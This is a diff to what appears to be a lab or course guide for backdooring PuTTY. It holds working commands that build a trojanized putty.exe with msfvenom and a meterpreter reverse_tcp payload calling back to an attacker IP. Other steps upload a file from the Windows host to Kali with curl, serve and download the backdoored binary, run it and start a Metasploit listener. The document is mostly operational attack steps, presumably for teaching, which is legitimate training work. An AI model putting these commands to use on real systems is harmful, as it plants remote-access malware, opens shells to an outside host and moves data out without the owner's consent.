@@ -123,6 +123,7 @@ Writing to Documents folder | Hide Artifacts | T1564
 On Kali:
 ```
 cd ~/Desktop
+pip3 install uploadserver --break-system-packages
 python3 -m uploadserver 8000
 ```
 On Windows:
@@ -132,19 +133,23 @@ curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\Users\champuser\Des
 ## Inject a listener with msfvenom
 On Kali:
 ```
-msfvenom -p windows/x64/meterpreter/reverse_tcp \
-  LHOST=10.0.17.39 \
-  LPORT=7777 \
-  -f exe \
-  --template ~/Desktop/putty.exe \
-  --keep-template-working \
-  -x ~/Desktop/putty.exe \
-  -o ~/Desktop/putty_backdoored.exe
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.39 LPORT=7777 -f exe -x ~/Desktop/putty.exe -o ~/Desktop/putty_bd.exe
 ```
 ### Key Flags to know
-`--keep-template-working` - ensures PuTTY still functions after injection
-`-x` - use the real putty.exe as the template
+`-x` - use the real putty.exe as the template<br>
 `-o` - output the backdoored binary
+
+## Transfer Putty 
+* kill uploadserver if it is still running
+On Kali:
+```
+cd ~/Desktop
+python3 -m http.server 8000
+```
+On Windows:
+```
+curl.exe http://10.0.17.39:8000/putty_bd.exe -o putty_bd.exe
+```
 
 ## Set up a Metasploit listener 
 On Kali:
@@ -158,21 +163,10 @@ set LPORT 6666
 exploit -j
 ```
 
-## Transfer Putty 
-* kill uploadserver if it is still running
-On Kali:
-```
-cd ~/Desktop
-python3 -m http.server 8000
-```
-On Windows:
-```
-curl.exe http://10.0.17.39:8000/putty_backdoored.exe -o putty_backdoored.exe
-```
 ## Execution 
 on Windows:
 ```
-.\putty_backdoored.exe
+.\putty_bd.exe
 ```
 Verify that:
 * PuTTy works
